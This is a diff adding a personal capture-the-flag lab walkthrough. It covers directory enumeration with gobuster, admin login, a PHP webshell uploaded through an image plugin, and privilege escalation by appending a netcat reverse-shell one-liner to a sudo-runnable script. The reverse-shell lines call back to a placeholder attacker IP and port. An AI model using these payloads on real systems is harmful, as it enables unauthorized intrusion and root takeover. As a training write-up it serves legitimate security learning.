@@ -1,0 +1,108 @@
+In this lab I attempted to gain a foothold on a web server via connecting to a target IP address and using gobuster to enumerate directories. I will search the directories for potential exploits to upload code. 
+
+##Start by first visiting the target IP address in Firefox 
+http://(target IP)
+##Right-click the page and inspect the HTML elements for any potential useful information.
+##Result: Once the body portion is expanded, a directory path is visible.
+
+##Add the newly found directory path to the url and try to visit the page
+##Results: Greeted with a blog home page.
+
+##Now I will attempt to use gobuster and a wordlist to enumerate the directories on the webpage for the blog. 
+##Using the gobuster directory command (dir), specify the URL (-u (targeturl)) and the wordlist (-w (path of wordlist file))
+gobuster dir -u (targeturl) -w (wordlist file path)
+##Results: After waiting a short amount of time, gobuster returns the enumerated directories as well as the URLs associated with them
+
+##Using the information obtained through the gobuster scan, I attempted to visit some of the directories.
+##Result: I found I can view the contents directory both public and private.
+##Most notably, we can see the users directory which displays the username for the admin login (admin)
+
+##Using the path obtained from the gobuster scan I will attempt to visit the admin log in page and attempt to log in with the credentials
+(targeturl/admin.php)
+##Results: I am successfully able to login as admin to the webserver
+
+##Once I am logged in as admin, I will poke around and attempt to look for vulnerablities to exploit. 
+##Results: A very enticing plugins directory was located. 
+##I will attempt to exploit the "My image" plugin in an attempt to upload a file containing a script for a reverse shell on the target machine.
+
+##Start by creating a simple .php file to see if code can be exucuted to begin with.
+cd /tmp
+vim image.php
+##Press insert to enable editing mode in vim and create a simple php script to check to see if code can be uploaded
+<?php system('whoami');?>
+##Press esc to exit edit mode in vim and !wq to save and exit 
+##Result: I created a test .php file to upload to test for code execution
+
+##Attempt to upload the newly created .php file to test for code execution by visiting the image plugin path on the website
+##Result: the whoami command displays the users, thus confirming code execution
+
+##Now that I have confirmed code execution is possible through exploiting the image plug in, I will now create a more spicy .php script (reverse shell)
+rm image.php
+vim image.php
+##Using a tool like www.revshells.com I generate the code for a reverse shell and netcat listener using my machine's IP address and add it to the image.php file
+<?php system('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc (host IP) (port) >/tmp/f');?>
+##Save and exit the image.php file and attempt to upload it to the webserver through the image plugin
+##Start the netcat listener with the command generated from the reverse shell script 
+##Go back to the image plug in directory and execute the image.php file on the webserver to test the reserves shell script
+##Results: The netcat listener displays that the target has successfully connected
+##Issue a test command to insure the connection is working
+whoami
+##Result: whoami returns the current user 
+
+##Now I will attempt to use python to execute more scripts for exploitation
+##Check and see if the webserver is running python
+python --version
+##Result: python not found
+python3 --version
+##Result: python3 was found running on the webserver
+
+##Attempt to import the python terminal module (pty)
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+##Result: I have successfully opened a terminal on the webserver
+
+##Capture the flag!!!!!!
+pwd
+cd /home
+ls
+cat user.txt
+##Result: Flag captured!!!!!
+
+
+
+##PRIV. ESCALATION TIME!
+##In the continuation of this module, I will attempt to gain elevated privledges on the target machine now that I have established a reverse shell connection
+
+##I will start by looking around in the user directory for nibbler for any juicy looking files/info 
+##Confirm current user
+whoami 
+ls
+unzip personal.zip
+##Result: personal.zip file was located and extrated and stuff directory was located and created
+
+##Check the contents of stuff directory by going to the filepath created by unziping the personal file
+cd personal/stuff
+cat monitor.sh
+##Result: Monitor.sh file was located and its contents were observed and it seems to be a script used to monitor system resources on the machine. 
+##Obersvation: This script contains somewhat powerful commands indicating some form of elevated privledges. I will attempt to test the waters so see what I can do as sudo.
+sudo -l 
+##Result: As suspected, we are able to run the monitor script as sudo without the password
+
+##I will attempt to add a line of code using the echo command into the monitor script to create a reverse shell to the root directory ran as sudo. 
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc (hostmachine IP) (hostmachine port) >/tmp/f' | tee -a monitor.sh
+##Confirm the line of code was added
+cat monitor.sh
+##Result: The reverse shell code was successfully added to the script
+
+##Now I will attempt to run the monitor script as sudo to execute the reverse shell to root
+sudo ./monitor.sh
+##Confirm successful connection to root
+whoami
+##Result: The command was ran successfully and I now have a reverse shell connection to root 
+
+##Now that I am root, I will poke around the root directory in search of the flag
+pwd
+cd /root
+ls 
+##Result: A juicy looking root.txt file was located
+cat root.txt 
+##Flag captured!!!!!
